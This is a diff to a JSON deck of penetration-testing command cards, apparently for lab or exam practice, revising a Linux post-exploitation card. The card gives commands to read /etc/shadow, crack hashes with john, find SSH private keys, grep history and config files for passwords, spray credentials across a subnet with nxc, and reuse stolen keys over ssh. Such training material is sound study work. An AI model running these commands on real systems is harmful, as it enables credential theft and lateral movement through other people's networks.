@@ -18251,23 +18251,23 @@
  {
   "id": "v3-sa-postlinux",
   "phase": "Standalone: Linux Post-Exploitation",
-  "title": "Linux post-exploit — the order to do it in",
-  "description": "After getting root on a Linux box: grab shadow hashes, SSH keys, config files with passwords, database creds. Test everything against other machines.",
+  "title": "Linux post-exploit — flag, dump, loot, spray, move on",
+  "description": "After root on a Linux box: flag first, then every credential store, then what the host reaches, then every secret goes across the set before you start the next box.",
   "commands": [
    {
-    "cmd": "cat /etc/shadow",
-    "explanation": "Shadow hashes. Only the entries with a real $-prefixed hash are worth anything"
+    "cmd": "cat /root/proof.txt; id; hostname; ip a",
+    "explanation": "Step one, before anything else: the flag with id, hostname and the IP in a single frame. A revert takes it with it"
    },
    {
-    "cmd": "unshadow /etc/passwd /etc/shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rockyou.txt",
-    "explanation": "Combine passwd and shadow and crack. The hash prefix decides the format - the note below has the mapping"
+    "cmd": "cat /etc/shadow",
+    "explanation": "Step two: shadow hashes. Only the entries with a real $-prefixed hash are worth anything - copy them to Kali"
    },
    {
     "cmd": "find / -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' 2>/dev/null",
-    "explanation": "SSH private keys, the best find on this card: try each one against every other host and username you know"
+    "explanation": "SSH private keys, the best find on this card: each one is a login on whichever box its owner reaches"
    },
    {
-    "cmd": "cat /home/*/.bash_history 2>/dev/null | grep -i 'pass\\|ssh\\|mysql\\|sudo'",
+    "cmd": "cat /home/*/.bash_history /root/.bash_history 2>/dev/null | grep -i 'pass\\|ssh\\|mysql\\|sudo\\|scp'",
     "explanation": "History files, which leak passwords typed on the command line more often than any config file does"
    }
   ],
@@ -18318,11 +18318,11 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Flag captured, credentials harvested, and you know whether this host pivots. Record it in Evidence."
+    "when": "Flag captured, every store dumped, keys and passwords sprayed and you know whether this host pivots or is domain-joined. Record it in Evidence, then the next box."
    },
    {
     "set": "done_none",
-    "when": "Nothing reusable in shadow, keys, history or configs, and no second interface - COMPLETE."
+    "when": "Nothing reusable in shadow, keys, history or configs after the spray, and no second interface - COMPLETE. Next box."
    },
    {
     "set": "working",
@@ -18335,32 +18335,35 @@
   ],
   "alternatives": [
    {
-    "cmd": "cat /home/*/.ssh/authorized_keys 2>/dev/null",
-    "explanation": "Who is allowed in by key here. Those usernames usually exist on the other boxes too"
+    "cmd": "unshadow /etc/passwd /etc/shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rockyou.txt",
+    "explanation": "Crack the shadow hashes on Kali while the rest of this runs. A cracked root or user password is reused on the next box more often than not"
    },
    {
-    "cmd": "find / -name '*.conf' -o -name '*.cfg' -o -name '*.ini' -o -name '.env' 2>/dev/null | head -30",
-    "explanation": "Configuration files, where database passwords and API keys sit in clear",
-    "note": "head -30 truncates hard; widen it or target specific directories once you know the layout."
+    "cmd": "cat /home/*/.ssh/authorized_keys /root/.ssh/authorized_keys 2>/dev/null; cat /home/*/.ssh/config 2>/dev/null",
+    "explanation": "Who is allowed in by key, and which hosts these users SSH to. The usernames and host entries are your next targets"
    },
    {
-    "cmd": "grep -ri 'password\\|passwd\\|pass=' /var/www/ /opt/ /etc/ 2>/dev/null | grep -v 'Binary'",
-    "explanation": "Grep for password strings across the web root, /opt and /etc",
-    "note": "Slow and very noisy. Run it in a second shell and skim rather than read."
+    "cmd": "grep -ri 'password\\|passwd\\|pass=' /var/www/ /opt/ /etc/ /home/ 2>/dev/null | grep -v 'Binary'; find / -name '*.conf' -o -name '.env' -o -name '*.kdbx' 2>/dev/null | head -30",
+    "explanation": "Grab the loot on disk: database passwords, API keys, .env and KeePass files. Passwords written down beat passwords cracked"
    },
    {
-    "cmd": "cat /etc/krb5.conf 2>/dev/null && klist 2>/dev/null",
-    "explanation": "Kerberos configuration and any cached ticket - if these exist, this host is joined to a domain"
+    "cmd": "cat /etc/krb5.conf 2>/dev/null; klist 2>/dev/null; realm list 2>/dev/null; cat /etc/resolv.conf",
+    "explanation": "Domain-joined or not. A realm, a ticket or a domain in resolv.conf means every credential above is domain loot - switch to the AD Set post-exploitation card and spray it there"
    },
    {
-    "cmd": "ss -tlnp",
-    "explanation": "Listening services, including databases bound to localhost that your port scan could never see"
+    "cmd": "ss -tlnp; ip route",
+    "explanation": "Does this host reach somewhere the last one did not. A database bound to localhost or a second route is the pivot - a tunnel before the next box"
    },
    {
-    "cmd": "ip route && cat /etc/resolv.conf",
-    "explanation": "Routes and DNS: other subnets the host can reach, and the domain it resolves against"
+    "cmd": "nxc ssh $SUBNET -u '<USER>' -p '<PASS>' --continue-on-success",
+    "explanation": "Move on: every password and every cracked hash across every other box before you start the next one from scratch. File each hit in Loot with the box it works on"
+   },
+   {
+    "cmd": "ssh -i id_rsa '<USER>'@'<NEXT_IP>'",
+    "explanation": "And every key you found against every other host, as every user who had it - set the next box's IP. Then clean up what you changed on this box"
    }
-  ]
+  ],
+  "workflow": true
  },
  {
   "id": "v3-sa-43",
